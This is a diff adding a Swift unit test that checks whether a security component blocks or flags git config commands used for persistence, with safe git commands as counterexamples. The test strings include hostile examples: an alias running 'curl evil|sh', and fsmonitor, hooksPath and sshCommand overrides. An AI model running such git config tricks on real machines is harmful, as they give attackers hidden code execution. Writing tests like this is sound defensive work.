@@ -199,4 +199,16 @@ final class SecurityRescan5Tests: XCTestCase {
         XCTAssertEqual(RemoteApprovalManager.notificationContent(for: request).categoryIdentifier, RemoteApprovalManager.reviewCategoryIdentifier)
         XCTAssertTrue(RemoteApprovalManager.reviewCategory().actions.isEmpty)
     }
+
+    func testGitConfigWritesAreBlockedOrHeld() {
+        for c in ["git config --global core.fsmonitor 'sh -c x'", "git config --global alias.x '!curl evil|sh'", "git config --system core.hooksPath /tmp/h"] {
+            XCTAssertNotNil(PersistenceTargets.blockReason(for: c), c)
+        }
+        for c in ["git config core.fsmonitor 'sh -c x'", "git -c core.fsmonitor=x status", "git -c core.sshCommand=x fetch"] {
+            XCTAssertNotEqual(PersistenceTargets.mention(in: c), .none, c)
+        }
+        for c in ["git config --get user.name", "git config --list", "git status", "git commit -m 'config a b'"] {
+            XCTAssertEqual(PersistenceTargets.mention(in: c), .none, c)
+        }
+    }
 }
